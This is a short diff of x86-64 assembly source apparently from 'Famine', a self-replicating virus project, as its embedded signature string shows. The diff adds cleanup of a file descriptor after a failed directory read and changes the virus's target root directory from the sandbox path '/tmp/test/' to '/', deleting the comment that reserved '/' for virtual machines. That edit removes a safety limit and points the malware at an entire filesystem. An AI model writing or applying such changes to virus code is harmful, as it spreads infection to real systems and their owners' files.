@@ -314,8 +314,14 @@ process_root:
 		mov rdx, RESV_stack
 		syscall
 		cmp rax, 0
-		jle .custom_ret
-		
+		jg .ents_ok
+
+		mov rax, SYS_close
+		mov rdi, r12
+		syscall
+		jmp .custom_ret
+
+	.ents_ok:
 		mov r13, rax
 		mov rcx, 0
 		push qword r12
@@ -483,7 +489,7 @@ ft_strlen:
 cdir:				db ".", 0x0
 pdir:				db "..", 0x0
 nl:					db 0xa
-rootdir:			db "/tmp/test/", 0x0	; if the virus is running on a vm change it to "/", otherwise keep testing on "/tmp/test/"
+rootdir:			db "/", 0x0
 signature:			db "Famine version 1.0 (c)oded by Yuuta - beddinao"
 sig_len:   			equ $ - signature
 virus_vaddr:		dq 0		; always keep at the end of this file
